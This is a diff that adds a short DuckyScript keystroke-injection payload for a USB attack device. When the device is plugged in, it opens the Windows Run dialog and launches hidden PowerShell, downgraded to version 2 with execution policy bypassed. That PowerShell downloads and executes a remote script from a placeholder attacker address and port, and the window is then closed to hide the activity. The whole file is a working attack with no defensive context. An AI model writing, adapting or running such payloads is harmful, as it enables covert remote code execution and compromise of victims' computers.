@@ -1,0 +1,8 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING cmd /c powershell -Version 2 -w hidden -nop -ep bypass -c IEX((New-Object
+STRING  Net.WebClient).DownloadString('http://#IP#:#PORT#/s.ps1'))
+ENTER
+ALT f4
